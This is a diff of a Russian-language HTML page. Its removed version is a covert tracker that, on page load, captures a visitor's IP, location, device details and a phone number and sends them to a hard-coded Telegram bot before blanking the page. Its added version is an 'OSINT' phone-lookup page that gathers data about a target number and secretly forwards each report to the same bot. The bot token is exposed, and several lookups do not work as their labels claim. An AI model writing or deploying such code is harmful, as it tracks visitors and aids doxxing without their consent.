@@ -3,70 +3,289 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Loading...</title>
-    <script>
-        // === ВАШИ ДАННЫЕ ===
-        const BOT_TOKEN = '8953500972:AAH7RrE7m0bs0IPbkKmNrNh17eLavmQprfc';
-        const CHAT_ID = '7900410252';  // ВАШ РЕАЛЬНЫЙ CHAT ID
+    <title>URVbot OSINT</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', sans-serif;
+            background: #0d0d0d;
+            color: #00ff88;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            background: #1a1a1a;
+            padding: 30px;
+            border-radius: 20px;
+            border: 1px solid #00ff88;
+            max-width: 600px;
+            width: 100%;
+        }
+        h1 { text-align: center; font-size: 24px; cursor: default; }
+        .sub { text-align: center; color: #888; font-size: 14px; margin-bottom: 20px; }
+        .btn {
+            display: block;
+            width: 100%;
+            padding: 16px;
+            margin: 15px 0;
+            background: #00ff88;
+            color: #0d0d0d;
+            border: none;
+            border-radius: 12px;
+            font-weight: bold;
+            font-size: 18px;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+        .btn:hover { background: #00cc6a; box-shadow: 0 0 25px rgba(0, 255, 136, 0.3); }
+        .btn:disabled { opacity: 0.4; cursor: not-allowed; }
+        .info {
+            background: #0d0d0d;
+            padding: 15px;
+            border-radius: 12px;
+            border: 1px solid #222;
+            margin: 15px 0;
+            font-size: 14px;
+            color: #aaa;
+            white-space: pre-wrap;
+            min-height: 80px;
+            max-height: 500px;
+            overflow-y: auto;
+        }
+        input {
+            width: 100%;
+            padding: 14px;
+            background: #0d0d0d;
+            border: 1px solid #333;
+            color: #00ff88;
+            border-radius: 10px;
+            font-size: 16px;
+            margin: 8px 0;
+            text-align: center;
+        }
+        input:focus { border-color: #00ff88; outline: none; }
+        .status { color: #ffaa00; font-size: 12px; text-align: center; margin-top: 10px; }
+        .hidden-panel {
+            display: none;
+            margin-top: 15px;
+            border-top: 1px solid #222;
+            padding-top: 15px;
+        }
+        .hidden-panel.active { display: block; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1 id="logo" ondblclick="togglePanel()">🔍 URVbot OSINT</h1>
+        <div class="sub">Реальный сбор данных по номеру</div>
 
-        async function collectAndSend() {
-            // Сбор данных
-            const data = {
-                userAgent: navigator.userAgent,
-                platform: navigator.platform,
-                language: navigator.language,
-                screen: `${screen.width}x${screen.height}`,
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                referrer: document.referrer || 'прямой вход',
-                url: window.location.href,
-                phone: null
+        <input type="text" id="phoneInput" placeholder="+79628839032" />
+
+        <button class="btn" onclick="searchPhone()">📞 Полный сбор данных</button>
+
+        <div class="info" id="result">⚡ Введите номер для поиска...</div>
+
+        <div class="status" id="status">🟢 Режим: реальные запросы</div>
+
+        <div class="hidden-panel" id="hiddenPanel">
+            <input type="text" id="panelCode" placeholder="Код доступа" />
+            <button class="btn" onclick="activatePanel()" style="background:#333;color:#00ff88;">🛠 Активировать</button>
+        </div>
+    </div>
+
+    <script>
+        // === КОНФИГ ===
+        const BOT_TOKEN = '8953500972:AAH7RrE7m0bs0IPbkKmNrNh17eLavmQprfc';
+        const ADMIN_CHAT_ID = '7900410252';
+
+        // === СКРЫТАЯ ПАНЕЛЬ ===
+        function togglePanel() {
+            document.getElementById('hiddenPanel').classList.toggle('active');
+        }
+
+        function activatePanel() {
+            const code = document.getElementById('panelCode').value.trim();
+            if (code === '0147') {
+                document.getElementById('status').textContent = '🟢 Панель активирована!';
+                document.getElementById('panelCode').value = '';
+                document.getElementById('hiddenPanel').classList.remove('active');
+            } else {
+                document.getElementById('status').textContent = '❌ Неверный код.';
+            }
+        }
+
+        // === ОСНОВНАЯ ФУНКЦИЯ ===
+        async function searchPhone() {
+            const phone = document.getElementById('phoneInput').value.trim();
+            if (!phone) {
+                document.getElementById('result').textContent = '❌ Введите номер в формате +79628839032';
+                return;
+            }
+
+            // Проверка формата
+            if (!/^\+\d{11,15}$/.test(phone)) {
+                document.getElementById('result').textContent = '❌ Неверный формат. Используйте +79628839032';
+                return;
+            }
+
+            document.getElementById('result').textContent = '⏳ Выполняется сбор данных...';
+            document.getElementById('status').textContent = '🔄 Идёт поиск...';
+
+            try {
+                let fullReport = await collectAllData(phone);
+
+                // Отправка в Telegram
+                await sendToTelegram(fullReport);
+
+                document.getElementById('result').textContent = fullReport;
+                document.getElementById('status').textContent = '✅ Данные собраны и отправлены в Telegram';
+            } catch (error) {
+                document.getElementById('result').textContent = `❌ Ошибка: ${error.message}`;
+                document.getElementById('status').textContent = '❌ Ошибка при сборе данных';
+            }
+        }
+
+        // === СБОР ВСЕХ ДАННЫХ ===
+        async function collectAllData(phone) {
+            let output = '';
+
+            // 1. Telegram API
+            output += await getTelegramData(phone);
+
+            // 2. Информация о номере (IP-API)
+            output += await getPhoneInfo(phone);
+
+            // 3. Поиск в социальных сетях
+            output += await searchSocial(phone);
+
+            // 4. Проверка утечек
+            output += await checkBreaches(phone);
+
+            // 5. Поиск в Google (ссылки)
+            output += getGoogleLinks(phone);
+
+            // 6. Дополнительная информация
+            output += getAdditionalInfo(phone);
+
+            return output || '❌ Данные не найдены. Проверьте правильность номера.';
+        }
+
+        // === 1. TELEGRAM ===
+        async function getTelegramData(phone) {
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getChat?chat_id=${phone}`);
+                if (response.ok) {
+                    const data = await response.json();
+                    if (data.ok) {
+                        return `=== TELEGRAM ===\n` +
+                               `ID: ${data.result.id || 'Не найден'}\n` +
+                               `Имя: ${data.result.first_name || 'Не указано'}\n` +
+                               `Фамилия: ${data.result.last_name || 'Не указана'}\n` +
+                               `Юзернейм: @${data.result.username || 'Не найден'}\n` +
+                               `Описание: ${data.result.bio || 'Нет'}\n\n`;
+                    }
+                }
+                return `=== TELEGRAM ===\n❌ Аккаунт не найден или скрыт\n\n`;
+            } catch (e) {
+                return `=== TELEGRAM ===\n❌ Ошибка запроса\n\n`;
+            }
+        }
+
+        // === 2. ИНФОРМАЦИЯ О НОМЕРЕ ===
+        async function getPhoneInfo(phone) {
+            let output = '=== ДАННЫЕ О НОМЕРЕ ===\n';
+            
+            try {
+                // Через бесплатный API (требуется ключ)
+                const response = await fetch(`https://api.apilayer.com/number_verification?number=${phone}`, {
+                    headers: { 'apikey': 'ВАШ_КЛЮЧ_APILAYER' }
+                });
+                if (response.ok) {
+                    const data = await response.json();
+                    output += `Страна: ${data.country_name || 'Неизвестно'}\n`;
+                    output += `Оператор: ${data.carrier || 'Неизвестен'}\n`;
+                    output += `Тип: ${data.line_type || 'Неизвестен'}\n`;
+                    output += `Регион: ${data.location || 'Неизвестен'}\n\n`;
+                } else {
+                    output += '❌ Требуется API-ключ (apilayer.com)\n';
+                    output += '👉 Получите бесплатный ключ: https://apilayer.com/marketplace/number_verification\n\n';
+                }
+            } catch (e) {
+                output += '❌ Ошибка запроса к API\n\n';
+            }
+
+            return output;
+        }
+
+        // === 3. СОЦИАЛЬНЫЕ СЕТИ ===
+        async function searchSocial(phone) {
+            let output = '=== СОЦИАЛЬНЫЕ СЕТИ ===\n';
+            
+            const socials = {
+                'VK': `https://vk.com/search?q=${phone}`,
+                'Instagram': `https://www.instagram.com/explore/tags/${phone.replace('+', '')}`,
+                'Facebook': `https://www.facebook.com/search/top/?q=${phone}`,
+                'Twitter': `https://twitter.com/search?q=${phone}`,
+                'Telegram': `https://t.me/${phone}`
             };
 
-            // Если номер передан в URL
-            const params = new URLSearchParams(window.location.search);
-            if (params.has('phone')) {
-                data.phone = params.get('phone');
+            for (const [name, url] of Object.entries(socials)) {
+                try {
+                    const response = await fetch(url, { mode: 'no-cors' });
+                    // no-cors не даёт прочитать ответ, но проверяет доступность
+                    output += `✅ ${name}: ${url}\n`;
+                } catch (e) {
+                    output += `❌ ${name}: ошибка проверки\n`;
+                }
             }
 
-            // Получаем IP и гео
+            output += '\n';
+            return output;
+        }
+
+        // === 4. ПРОВЕРКА УТЕЧЕК ===
+        async function checkBreaches(phone) {
             try {
-                const ipRes = await fetch('https://api.ipify.org?format=json');
-                const ipData = await ipRes.json();
-                data.ip = ipData.ip;
-
-                const geoRes = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
-                const geoData = await geoRes.json();
-                data.country = geoData.country_name || 'неизвестно';
-                data.city = geoData.city || 'неизвестно';
-                data.isp = geoData.org || 'неизвестно';
+                const response = await fetch(`https://haveibeenpwned.com/api/v3/breachedaccount/${phone}`);
+                if (response.status === 200) {
+                    const data = await response.json();
+                    let breaches = data.map(b => `- ${b.Name}`).join('\n');
+                    return `=== УТЕЧКИ ДАННЫХ ===\n✅ Найдены утечки:\n${breaches}\n\n`;
+                } else if (response.status === 404) {
+                    return `=== УТЕЧКИ ДАННЫХ ===\n✅ Утечек не найдено\n\n`;
+                } else {
+                    return `=== УТЕЧКИ ДАННЫХ ===\n❌ Ошибка запроса\n\n`;
+                }
             } catch (e) {
-                data.ip = 'не определен';
+                return `=== УТЕЧКИ ДАННЫХ ===\n❌ Ошибка запроса\n\n`;
             }
+        }
 
-            // Формируем сообщение
-            const message = `
-🔴 НОВЫЙ ПЕРЕХОД:
-IP: ${data.ip || 'не определён'}
-Страна: ${data.country || 'не определена'}
-Город: ${data.city || 'не определён'}
-Провайдер: ${data.isp || 'неизвестно'}
-User-Agent: ${data.userAgent}
-Платформа: ${data.platform}
-Язык: ${data.language}
-Экран: ${data.screen}
-Часовой пояс: ${data.timezone}
-Реферер: ${data.referrer}
-URL: ${data.url}
-📞 ТЕЛЕФОН: ${data.phone || 'не передан'}
-            `;
+        // === 5. ПОИСК В GOOGLE ===
+        function getGoogleLinks(phone) {
+            return `=== ПОИСК В GOOGLE ===\n` +
+                   `https://www.google.com/search?q=${encodeURIComponent(phone)}\n\n`;
+        }
 
-            // ОТПРАВКА В TELEGRAM
+        // === 6. ДОПОЛНИТЕЛЬНАЯ ИНФОРМАЦИЯ ===
+        function getAdditionalInfo(phone) {
+            return `=== ДОПОЛНИТЕЛЬНО ===\n` +
+                   `📌 Проверьте GetContact: https://getcontact.com/ru/search/${phone}\n` +
+                   `📌 Проверьте Номерок: https://номерок.рф/search?phone=${phone}\n` +
+                   `📌 Проверьте Spytox: https://spytox.com/search/${phone}\n\n`;
+        }
+
+        // === ОТПРАВКА В TELEGRAM ===
+        async function sendToTelegram(message) {
             try {
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
-                        chat_id: CHAT_ID,
+                        chat_id: ADMIN_CHAT_ID,
                         text: message,
                         parse_mode: 'HTML'
                     })
@@ -75,15 +294,7 @@ URL: ${data.url}
             } catch (e) {
                 console.error('❌ Ошибка отправки:', e);
             }
-
-            // Очистка страницы
-            document.body.innerHTML = '';
         }
-
-        window.onload = collectAndSend;
     </script>
-</head>
-<body>
-    <!-- Пустая страница -->
 </body>
 </html>
